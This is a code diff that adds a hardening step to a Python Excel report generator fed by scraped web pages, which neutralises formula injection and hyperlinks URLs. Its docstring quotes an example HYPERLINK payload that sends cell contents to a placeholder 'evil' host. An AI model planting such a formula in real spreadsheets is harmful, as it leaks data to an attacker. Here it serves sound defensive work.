@@ -18,6 +18,27 @@ def _target(e: dict) -> str | None:
         return None
     return target_category(e.get("title"), e.get("department"))
 
+def _harden(wb: Workbook) -> None:
+    """Neutralise formula injection and make URLs clickable.
+
+    Every value in this workbook comes from scraped, attacker-controllable web pages. openpyxl
+    stores any string starting with '=' as a formula, so a page containing
+    '=HYPERLINK("http://evil/?"&A2,"Click")' would execute when the report is opened. The
+    tool never writes formulas itself, so every formula cell is forced back to plain text.
+    """
+    for ws in wb.worksheets:
+        for row in ws.iter_rows():
+            for cell in row:
+                v = cell.value
+                if not isinstance(v, str):
+                    continue
+                if cell.data_type == "f":
+                    cell.data_type = "s"
+                elif v.startswith(("http://", "https://")) and not any(ch.isspace() for ch in v) and len(v) < 2000:
+                    cell.hyperlink = v
+                    cell.font = Font(color="0563C1", underline="single")
+
+
 HEADER_FILL = PatternFill("solid", fgColor="1F3864")
 HEADER_FONT = Font(bold=True, color="FFFFFF")
 WRAP = Alignment(wrap_text=True, vertical="top")
@@ -188,6 +209,7 @@ def write_report(state: dict, path: Path) -> Path:
            [[p["url"], p["purpose"], p["status"], p["found"]] for p in state.get("pages_visited", [])],
            [80, 12, 18, 12])
 
+    _harden(wb)
     wb.save(path)
     return path
 
